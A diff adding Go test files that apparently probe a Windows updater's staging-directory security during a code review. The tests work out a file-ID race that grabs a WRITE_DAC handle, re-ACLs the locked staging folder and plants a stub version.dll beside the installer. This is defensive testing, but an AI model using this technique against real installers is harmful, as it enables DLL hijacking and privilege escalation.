@@ -1,0 +1,218 @@
+//go:build windows
+
+package updater
+
+import (
+	"bytes"
+	"os"
+	"path/filepath"
+	"sync"
+	"sync/atomic"
+	"syscall"
+	"testing"
+	"time"
+	"unsafe"
+)
+
+// Review probes for #108 at 6c62f1c.
+
+var (
+	rvOpenFileByID    = syscall.NewLazyDLL("kernel32.dll").NewProc("OpenFileById")
+	rvGetFinalPath    = syscall.NewLazyDLL("kernel32.dll").NewProc("GetFinalPathNameByHandleW")
+	rvSetKernelObjSec = syscall.NewLazyDLL("advapi32.dll").NewProc("SetKernelObjectSecurity")
+)
+
+type rvFileIDDesc struct {
+	Size uint32
+	Type int32
+	ID   int64
+	_    int64
+}
+
+func rvFileID(h syscall.Handle) (uint64, error) {
+	var fi syscall.ByHandleFileInformation
+	if err := syscall.GetFileInformationByHandle(h, &fi); err != nil {
+		return 0, err
+	}
+	return uint64(fi.FileIndexHigh)<<32 | uint64(fi.FileIndexLow), nil
+}
+
+func rvOpenByID(vol syscall.Handle, id uint64, access uint32) (syscall.Handle, error) {
+	d := rvFileIDDesc{Size: 24, Type: 0, ID: int64(id)}
+	share := uint32(syscall.FILE_SHARE_READ | syscall.FILE_SHARE_WRITE | syscall.FILE_SHARE_DELETE)
+	r, _, e := rvOpenFileByID.Call(uintptr(vol), uintptr(unsafe.Pointer(&d)), uintptr(access), uintptr(share), 0, syscall.FILE_FLAG_BACKUP_SEMANTICS)
+	if syscall.Handle(r) == syscall.InvalidHandle {
+		return 0, e
+	}
+	return syscall.Handle(r), nil
+}
+
+func rvFinalPath(h syscall.Handle) string {
+	buf := make([]uint16, 1024)
+	n, _, _ := rvGetFinalPath.Call(uintptr(h), uintptr(unsafe.Pointer(&buf[0])), uintptr(len(buf)), 0)
+	return syscall.UTF16ToString(buf[:n])
+}
+
+// Claim check: can a directory created through NtCreateFile with an OWNER RIGHTS entry
+// (no WRITE_DAC for anyone) still be re-ACLed through its creation handle? And the
+// alternative: create with the owner's implicit WRITE_DAC, immediately drop it with an
+// OW entry through the creation handle, and lock later through that same handle.
+func TestReview108bWriteDACAtCreation(t *testing.T) {
+	user, _ := currentUserSID()
+	tok := filteredUserToken(t)
+	locked, freeL, _ := securityDescriptor(lockedDirSDDL(user))
+	defer freeL()
+	owSD, freeOW, _ := securityDescriptor("D:P(A;;" + userDirRights + ";;;" + user + ")(A;;" + userDirRights + ";;;OW)(A;;FRFX;;;SY)(A;;FRFX;;;BA)")
+	defer freeOW()
+	plain, freeP, _ := securityDescriptor(stagingDirSDDL(user))
+	defer freeP()
+
+	d1 := filepath.Join(t.TempDir(), "ow-at-create")
+	h1, err := createDir(d1, owSD, stagingDirAccess)
+	t.Logf("A) create with OW, request WRITE_DAC: err=%v", err)
+	if err == nil {
+		r, _, e := rvSetKernelObjSec.Call(uintptr(h1), daclSecurityInformation|protectedDACLSecurityInformation, locked)
+		t.Logf("A) re-ACL through creation handle: ok=%v (%v)", r != 0, e)
+		syscall.CloseHandle(h1)
+	}
+
+	d2 := filepath.Join(t.TempDir(), "drop-then-lock")
+	h2, err := createDir(d2, plain, stagingDirAccess)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer syscall.CloseHandle(h2)
+	r, _, e := rvSetKernelObjSec.Call(uintptr(h2), daclSecurityInformation|protectedDACLSecurityInformation, owSD)
+	t.Logf("B) drop owner WRITE_DAC through creation handle: ok=%v (%v)", r != 0, e)
+	asFilteredUser(tok, func() {
+		p, _ := syscall.UTF16PtrFromString(d2)
+		h, err := syscall.CreateFile(p, 0x00040000|0x00020000, 7, nil, syscall.OPEN_EXISTING, syscall.FILE_FLAG_BACKUP_SEMANTICS, 0)
+		t.Logf("B) other same-user open with WRITE_DAC after drop: err=%v", err)
+		if err == nil {
+			syscall.CloseHandle(h)
+		}
+	})
+	if err := os.WriteFile(filepath.Join(d2, "f"), []byte("x"), 0o600); err != nil {
+		t.Logf("B) add file after drop: %v", err)
+	}
+	r, _, e = rvSetKernelObjSec.Call(uintptr(h2), daclSecurityInformation|protectedDACLSecurityInformation, locked)
+	t.Logf("B) later lock through the same creation handle: ok=%v (%v)", r != 0, e)
+	_ = os.Remove(filepath.Join(d2, "f"))
+	t.Error("review probe: see log")
+}
+
+// A handle to the staging directory opened by file ID (no name, no listing needed)
+// while it still carries the owner's implicit WRITE_DAC re-ACLs it after stage()
+// locked and verified it, and plants a DLL beside the held installer.
+func TestReview108bStagingDirByFileID(t *testing.T) {
+	tmp := t.TempDir()
+	t.Setenv("TMP", tmp)
+	t.Setenv("TEMP", tmp)
+	tok := filteredUserToken(t)
+	pv, _ := syscall.UTF16PtrFromString(tmp)
+	vol, err := syscall.CreateFile(pv, 0, 7, nil, syscall.OPEN_EXISTING, syscall.FILE_FLAG_BACKUP_SEMANTICS, 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer syscall.CloseHandle(vol)
+
+	// Attacker: free a pool of MFT records whose sequence numbers it knows.
+	var candidates []uint64
+	asFilteredUser(tok, func() {
+		pool := filepath.Join(tmp, "pool")
+		_ = os.Mkdir(pool, 0o700)
+		for i := 0; i < 512; i++ {
+			p := filepath.Join(pool, "f"+string(rune('a'+i%26))+string(rune('a'+i/26)))
+			f, err := os.Create(p)
+			if err != nil {
+				continue
+			}
+			id, _ := rvFileID(syscall.Handle(f.Fd()))
+			f.Close()
+			_ = os.Remove(p)
+			rec, seq := id&0xFFFFFFFFFFFF, id>>48
+			for s := seq; s < seq+3; s++ {
+				candidates = append(candidates, s<<48|rec)
+			}
+		}
+	})
+	t.Logf("attacker candidates: %d", len(candidates))
+
+	var mu sync.Mutex
+	got := map[uint64]syscall.Handle{}
+	var stop atomic.Bool
+	var wg sync.WaitGroup
+	wg.Add(1)
+	go func() {
+		defer wg.Done()
+		asFilteredUser(tok, func() {
+			for !stop.Load() {
+				for _, id := range candidates {
+					mu.Lock()
+					_, have := got[id]
+					mu.Unlock()
+					if have {
+						continue
+					}
+					if h, err := rvOpenByID(vol, id, 0x00040000|0x00020000|0x00100000); err == nil {
+						mu.Lock()
+						got[id] = h
+						mu.Unlock()
+					}
+				}
+			}
+		})
+	}()
+	time.Sleep(50 * time.Millisecond)
+
+	data := append(append([]byte{}, exeBytes...), bytes.Repeat([]byte{0x5a}, 32<<20)...)
+	_ = captureLaunch(t)
+	var report []string
+	shellExecute = func(file, _ string) error {
+		stop.Store(true)
+		wg.Wait()
+		sd, free, _ := securityDescriptor("D:P(A;;FA;;;" + mustSID(t) + ")")
+		defer free()
+		stagingDir := filepath.Dir(file)
+		mu.Lock()
+		defer mu.Unlock()
+		asFilteredUser(tok, func() {
+			for _, h := range got {
+				p := rvFinalPath(h)
+				report = append(report, "attacker holds WRITE_DAC handle to "+p)
+				if r, _, _ := rvSetKernelObjSec.Call(uintptr(h), daclSecurityInformation|protectedDACLSecurityInformation, sd); r != 0 {
+					report = append(report, "  re-ACLed it")
+				}
+			}
+			if os.WriteFile(filepath.Join(stagingDir, "version.dll"), []byte("MZ dll"), 0o600) == nil {
+				report = append(report, "BYPASS: planted version.dll beside "+file+" after stage() locked and verified it")
+			}
+		})
+		t.Cleanup(func() { _ = os.RemoveAll(stagingDir); _ = os.Remove(filepath.Dir(stagingDir)) })
+		return nil
+	}
+	err = installWindows(data, UpdateInfo{Version: "2.0.0"}, WindowsConfig{}, true, nil)
+	stop.Store(true)
+	wg.Wait()
+	for _, h := range got {
+		syscall.CloseHandle(h)
+	}
+	t.Logf("installWindows err=%v; hits=%d", err, len(got))
+	for _, l := range report {
+		t.Log(l)
+	}
+	for _, l := range report {
+		if bytes.HasPrefix([]byte(l), []byte("BYPASS")) {
+			t.Error(l)
+		}
+	}
+	t.Error("review probe: see log")
+}
+
+func mustSID(t *testing.T) string {
+	s, err := currentUserSID()
+	if err != nil {
+		t.Fatal(err)
+	}
+	return s
+}
